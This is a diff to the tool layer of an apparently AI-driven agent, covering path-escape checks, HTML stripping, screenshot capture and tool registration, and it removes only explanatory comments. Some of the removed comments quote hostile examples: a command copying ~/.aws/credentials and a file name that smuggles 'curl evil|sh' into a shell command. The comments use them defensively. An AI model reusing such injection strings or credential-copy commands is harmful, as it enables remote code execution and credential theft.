@@ -500,10 +500,6 @@ async function applyFilePlan(steps, ctx) {
 function filePlanResult(outcome) {
   const { batchId, total, lines, applications, failed } = outcome;
   // The receipt is what the turn counts and the guard checks (issue #136).
-  // It says, per operation, what was asked for and what happened — so
-  // "applied 3 of 12" is a fact read off the batch, not a sentence parsed by
-  // a regex. Only the first few failures are named: a receipt is a record,
-  // not a second copy of the output.
   const applied = applications.filter((op) => op.status === "applied").length;
   const failedOps = applications.filter((op) => op.status === "failed");
   const receipt = {
@@ -905,11 +901,6 @@ export function describeEscapes(command) {
   const outside = new Set();
 
   // Absolute paths, plus the two forms that expand into one. The old pattern
-  // matched only `/word/...`, so `cp ~/.aws/credentials ./creds` — the exact
-  // shape of a credential exfiltration — produced no warning at all, and
-  // neither did `cd $HOME`. It also never looked at Windows arguments, where
-  // every absolute path starts `C:\` or `\\server\`, so on that platform the
-  // warning could not fire however far the command reached.
   const POSIX = /(?:^|[\s'"=])((?:~|\$HOME|\$\{HOME\})[\w./@+-]*|\/[\w.\-+@]+(?:\/[\w.\-+@]*)*)/g;
   const WINDOWS = /(?:^|[\s'"=])((?:[A-Za-z]:[\\/]|\\\\)[^\s'";|&<>()]*)/g;
   const text = String(command);
@@ -930,9 +921,6 @@ export function describeEscapes(command) {
     })();
 
     // Separator- and case-aware: a Windows root is `C:\ws`, not `C:/ws`, and
-    // NTFS does not care which case either side was typed in. The old
-    // `startsWith(root + "/")` answered "outside" for every path on that
-    // platform, including the ones sitting inside the workspace.
     const inside = roots.some((root) => {
       if (isWithin(root, path) || isWithin(root, real)) return true;
       try {
@@ -2596,10 +2584,6 @@ export const TOOLS = [
         let m;
         while ((m = re.exec(html)) && results.length < 6) {
           // Search results are HTML. This text is heading for a model, not a
-          // browser, but "strip tags once" is not stripping: `<<b>>` becomes
-          // `<b>` and a single pass leaves a tag behind (CodeQL was right).
-          // Strip to a fixed point, and never decode &lt;/&gt; back into angle
-          // brackets, so the result cannot contain a tag at all.
           const decode = (s) => {
             let out = s;
             for (let pass = 0; pass < 5; pass++) {
@@ -3480,16 +3464,6 @@ export const TOOLS = [
       await mkdir(dirname(target), { recursive: true });
 
       // No shell, and no interpolation of the path into a program.
-      //
-      // This used to be runShell(`screencapture -x "${target}"`), which looked
-      // careful and was a command injection: double quotes do not stop $(...)
-      // inside them. `resolveInWorkspace` only proves the path is inside the
-      // workspace — it says nothing about shell metacharacters, and
-      // "shot$(curl evil|sh).png" is a perfectly legal name in there.
-      //
-      // Every one of these binaries takes its argument as argv, so let them.
-      // The Windows script reads the path from the environment instead of
-      // having it pasted into the script text, for the same reason.
       const WINDOWS_SCRIPT =
         "Add-Type -AssemblyName System.Windows.Forms,System.Drawing; " +
         "$b=[System.Windows.Forms.Screen]::PrimaryScreen.Bounds; " +
@@ -4004,9 +3978,6 @@ export const TOOLS = [
       const { desktop } = await import("./desktop.js");
       const clean = String(name ?? "").trim();
       // Client-side bound first, mirroring the companion's ValidAppKey: a
-      // plain name only. The companion re-validates and only ever uses the
-      // name as a dictionary key into approved executables — never as a
-      // path, argument or command line.
       if (!clean || clean.length > WINDOW_QUERY_MAX || /[^a-z0-9 \-_.]/i.test(clean) || clean.includes("..")) {
         return { ok: false, output: "Give a plain application name (letters, digits, spaces, '-', '_', '.'), not a path or command. Nothing was started." };
       }
@@ -4364,10 +4335,6 @@ export function toolSchemas({ includeTool = null, compact = false, maxTokens = n
     }));
 
   // Adding tools must not make the default 8k context smaller than its own
-  // system prompt plus the current turn. Keep full descriptions whenever they
-  // fit under the active token budget; when `compact: true` is passed by the
-  // router for tight local budgets, trim only verbose prose (never names,
-  // parameter keys, types, enums, defaults, or required fields).
   const defaultMax = Math.max(1200, Number(config.numCtx) - Number(config.numPredict) - 1600);
   const maxToolTokens = Number.isFinite(maxTokens) && maxTokens > 0
     ? Number(maxTokens)
@@ -4585,9 +4552,6 @@ export function registerTool(tool, { dangerous = Boolean(tool.dangerous) } = {})
   }
   const registered = { parameters: { type: "object", properties: {} }, ...tool };
   // Built-ins are the immutable TOOLS table; anything admitted through this
-  // function is an extension. Macros may pre-approve only built-in reversible
-  // actions, never a third-party tool's self-declared trust. A non-enumerable
-  // symbol keeps that provenance out of schemas, JSON and user-visible output.
   Object.defineProperty(registered, Symbol.for("quasnooze.tool.origin"), {
     value: "extension",
     enumerable: false,
